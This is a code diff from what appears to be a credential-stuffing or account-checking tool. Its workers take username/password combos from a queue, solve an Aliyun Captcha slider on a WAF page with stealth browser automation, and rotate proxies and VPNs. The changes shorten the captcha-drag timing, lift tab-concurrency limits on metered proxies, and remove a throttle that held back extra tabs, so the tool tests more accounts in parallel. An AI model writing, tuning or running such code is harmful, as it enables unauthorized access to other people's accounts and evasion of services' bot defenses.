@@ -2941,8 +2941,8 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
             return 1.04 if cur_m < 1.0 else 0.96
 
         if _USING_PATCHRIGHT:
-            # Aliyun Captcha needs a brief beat after DOM mount for pointer/sensor init.
-            await asyncio.sleep(0.35)
+            # Aliyun Captcha needs a brief beat after DOM mount for pointer/sensor init (plus ~0.22s drag approach before mousedown).
+            await asyncio.sleep(0.18)
         mult = 1.0
         for _try_idx in range(3):
             if _try_idx > 0:
@@ -2975,7 +2975,7 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                                 break
                         if refreshed_box:
                             if _USING_PATCHRIGHT:
-                                await asyncio.sleep(0.35)
+                                await asyncio.sleep(0.18)
                             box = refreshed_box
                         elif cur_box:
                             box = cur_box
@@ -7146,7 +7146,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         or (not base_proxy_info and pool and all(_is_metered_slot_url(p) for p in pool))
     )
     _req_tabs        = int(tabs_per_ctx or (2 if TWO_TAB else 1))
-    n_tabs           = max(1, min(2 if is_metered_slot else 6, _req_tabs))
+    n_tabs           = max(1, min(6, _req_tabs))
     ctx              = None
     owned_cdp_b      = None
     owned_bridge_ref = None
@@ -7941,7 +7941,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             if p_tab is not None:
                                 my_gen = ctx_gen
                                 inflight_tabs += 1
-                            elif tab_idx > 0 and slider_cleared and (ctx_accts >= 1 or stats['checked'] >= 1 or tab0_done) and not (wave_limit and _checked_plus_pending() >= wave_limit):
+                            elif tab_idx > 0 and slider_cleared and not (wave_limit and _checked_plus_pending() >= wave_limit):
                                 can_create_tab = True
                                 my_gen = ctx_gen
                                 inflight_tabs += 1
@@ -7991,9 +7991,6 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             combo_q.task_done()
                             done_item = True
                             break
-                        if tab_idx > 0 and ctx is not None and slider_cleared and ctx_accts < 1 and stats['checked'] < 1 and not tab0_done:
-                            await asyncio.sleep(0.25)
-                            continue
                         p2_miss += 1
                         if p2_miss > 10:
                             combo_q.put_nowait((u, pw))
@@ -10196,7 +10193,7 @@ async def async_main():
                 w_pool = [p for p in live_pool if not _is_metered_slot_url(p)] or ([p_info] if p_info else live_pool)
             else:
                 w_pool = live_pool
-            w_tabs = min(2, tabs_per_ctx) if (w_is_metered and tabs_per_ctx > 1) else (1 if w_is_metered else tabs_per_ctx)
+            w_tabs = max(1, min(6, tabs_per_ctx)) if tabs_per_ctx else 1
             async def _ensure_slot(force_relaunch: bool = False, stale_browser=None):
                 return await ensure_browser_slot(b_idx, force_relaunch=force_relaunch, stale_browser=stale_browser)
             while (combo_q.pending > 0) and not (wave_limit and _checked_plus_pending() >= wave_limit) and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
